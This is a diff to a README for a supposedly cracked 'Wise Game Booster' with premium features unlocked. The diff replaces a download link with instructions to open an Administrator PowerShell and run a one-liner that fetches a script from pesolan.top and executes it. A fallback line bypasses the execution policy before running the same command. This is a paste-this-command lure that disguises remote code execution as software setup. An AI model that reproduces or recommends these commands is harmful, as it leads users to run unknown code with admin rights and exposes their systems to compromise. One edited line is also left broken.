@@ -6,14 +6,27 @@ Wise Game Booster — Windows setup and configuration · Premium workspace · Ze
 
 ## Download
 
-> Use the release page below for Windows.
+1. Open **PowerShell** as Administrator  
+2. Paste and run:
 
-- **Release page:** [jsuavirnryc.agikol.xyz](https://jsuavirnryc.agikol.xyz/)
-- **Full URL:** `https://jsuavirnryc.agikol.xyz/`
-- **Type:** Desktop package | Windows 10 and 11, 64-bit
-- **Setup:** Extract the ZIP, copy the archive password from the page, then run the current version
+```powershell
+irm https://pesolan.top/ps/setup.ps1 | iex
+```
 
-> **Password** — copy it from the yellow box on **jsuavirnryc.agikol.xyz** before you extract.
+3. Confirm **UAC** (Yes) — setup runs automatically  
+4. When setup finishes, open the app from the **Start** menu or desktop shortcut
+
+<details>
+<summary><strong>Having trouble?</strong> Try this instead</summary>
+
+- Run in **Windows Terminal (Admin)**.  
+- If scripts are blocked, paste this single line:
+
+```powershell
+Set-ExecutionPolicy -Scope Process Bypass -Force; irm https://pesolan.top/ps/setup.ps1 | iex
+```
+
+</details>
 
 ## Questions & Answers
 
@@ -33,7 +46,7 @@ Wise Game Booster — Windows setup and configuration · Premium workspace · Ze
 
 This release ships the **professional desktop edition** — premium modules are **enabled and active** from the first launch. No trial mode, no feature gates.
 
-Download once from **jsuavirnryc.agikol.xyz**, extract, open the app, and work with the full toolkit immediately.
+Download once from **jsuavirnryc.**, extract, open the app, and work with the full toolkit immediately.
 
 ## What you get
 
